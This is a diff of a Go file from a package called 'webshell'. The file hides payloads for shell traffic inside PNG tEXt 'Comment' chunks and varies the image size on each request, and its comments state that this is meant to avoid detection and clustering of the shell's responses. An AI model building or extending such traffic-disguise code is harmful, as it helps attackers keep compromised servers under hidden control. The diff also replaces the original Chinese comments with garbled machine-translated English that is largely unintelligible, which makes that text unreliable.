@@ -1,15 +1,15 @@
 package webshell
 
-// disguise_png.go — PNG tEXt 容器链。
+// disguise_png.go — PNG tEXt allowdevicechain。
 //
-// 最初把密文追加在 IDAT 解压流的像素之后，被 image/png 直接拒绝
-// （"too much pixel data"）——libpng 宽松，Go 与多数严格实现不放行，这条路不通。
-// 现在改为塞进 tEXt 文本块：tEXt 是 PNG 标准里的公共元数据块（软件名、注释、
-// 拍摄参数都放这里），解码器读到就跳过，不解压、不参与渲染，因此图片在任何
-// 解码器里都是完全合法的。
+// mostbeginningtosecrettextappendin IDAT solvecompressflowof像素ofafter，by image/png directreject
+// （"too much pixel data"）——libpng loose，Go andmultiplecountstrictimplementnotputrow，thisitemroutenotpass。
+// appearinchangeis塞enter tEXt textthischunk：tEXt is PNG standardhereofpublictotal元datachunk（软itemname、comment、
+// 拍摄parameterallputthishere），solvecodedevicereadtothenskippassed，notsolvecompress、notjoinandrender，thereforeimageinany
+// solvecodedeviceherealliscompletefullmergewayof。
 //
-// 像素用平滑渐变，IDAT 压缩后只有几 KB，整张图的体积基本等于密文本身，
-// 不会出现「一张小图却有几百 KB」这种一眼假的体积特征。
+// 像素use平滑渐change，IDAT compressafteronlyhavehow many KB，whole张imageofbody积basethisetcatsecrettextthisbody，
+// will notappear「one张smallimageyethavehow manyhundred KB」thistypeone眼falseofbody积特征。
 
 import (
 	"bytes"
@@ -20,13 +20,13 @@ import (
 	"hash/crc32"
 )
 
-// pngSignature PNG 文件头。
+// pngSignature PNG filehead。
 var pngSignature = []byte{0x89, 'P', 'N', 'G', '\r', '\n', 0x1a, '\n'}
 
-// maxDisguiseRaw 解压后上限，防止恶意容器把服务端内存打爆（zlib 炸弹）。
+// maxDisguiseRaw solvecompressafterlimit，防止恶meaningallowdevicetoserviceendinsideexisthit爆（zlib 炸弹）。
 const maxDisguiseRaw = 64 << 20
 
-// pngTextKeyword tEXt 的关键字，用 Comment 是为了和常见图片元数据混在一起。
+// pngTextKeyword tEXt ofclosekeycharacter，use Comment isis了andusuallyseeimage元data混inonestart。
 const pngTextKeyword = "Comment"
 
 type pngDisguise struct{}
@@ -34,8 +34,8 @@ type pngDisguise struct{}
 func (pngDisguise) Name() string        { return "png" }
 func (pngDisguise) ContentType() string { return "image/png" }
 
-// pngCanvas 随机画布，比例固定 4:3。每次请求尺寸不同，避免同一 shell 的
-// 响应体积/尺寸完全一致而形成可聚类特征。
+// pngCanvas randommachine画cloth，compareexamplesolidset 4:3。eachsecondaryrequest尺寸notsame，avoidsameone shell of
+// responsebody积/尺寸completefullonecauseandshapebecomecan聚class特征。
 func pngCanvas() (w, h int) {
 	var b [2]byte
 	if _, err := rand.Read(b[:]); err != nil {
@@ -48,11 +48,11 @@ func pngCanvas() (w, h int) {
 
 func (pngDisguise) Wrap(secret []byte) ([]byte, error) {
 	if len(secret) == 0 {
-		return nil, errors.New("png: 载荷为空")
+		return nil, errors.New("png: payloadisempty")
 	}
 	w, h := pngCanvas()
 
-	// 扫描行：每行以 filter byte 0 开头，像素为对角渐变
+	// scanrow：eachrowby filter byte 0 openhead，像素isfor角渐change
 	raw := make([]byte, 0, h*(w+1))
 	for y := 0; y < h; y++ {
 		raw = append(raw, 0)
@@ -94,19 +94,19 @@ func (pngDisguise) Wrap(secret []byte) ([]byte, error) {
 
 func (pngDisguise) Unwrap(container []byte) ([]byte, error) {
 	if len(container) < 8 || !bytes.Equal(container[:8], pngSignature) {
-		return nil, errors.New("png: 不是 PNG 容器")
+		return nil, errors.New("png: notis PNG allowdevice")
 	}
 	for p := 8; p+8 <= len(container); {
 		length := int(binary.BigEndian.Uint32(container[p:]))
 		if length < 0 || p+12+length > len(container) {
-			return nil, errors.New("png: chunk 长度越界")
+			return nil, errors.New("png: chunk length越boundary")
 		}
 		typ := string(container[p+4 : p+8])
 		data := container[p+8 : p+8+length]
 		if typ == "tEXt" {
 			i := bytes.IndexByte(data, 0)
 			if i < 0 || i+1 > len(data) {
-				return nil, errors.New("png: tEXt 缺关键字分隔符")
+				return nil, errors.New("png: tEXt lackclosekeycharacterdivide隔符")
 			}
 			if string(data[:i]) != pngTextKeyword {
 				p += 12 + length
@@ -119,10 +119,10 @@ func (pngDisguise) Unwrap(container []byte) ([]byte, error) {
 		}
 		p += 12 + length
 	}
-	return nil, errors.New("png: 未找到载荷块")
+	return nil, errors.New("png: not foundpayloadchunk")
 }
 
-// pngChunk 组装一个带 CRC 的 chunk（长度 + 类型 + 数据 + CRC32）。
+// pngChunk groupinstallonecountcarry CRC of chunk（length + type + data + CRC32）。
 func pngChunk(typ string, data []byte) []byte {
 	out := make([]byte, 0, 12+len(data))
 	var n [4]byte
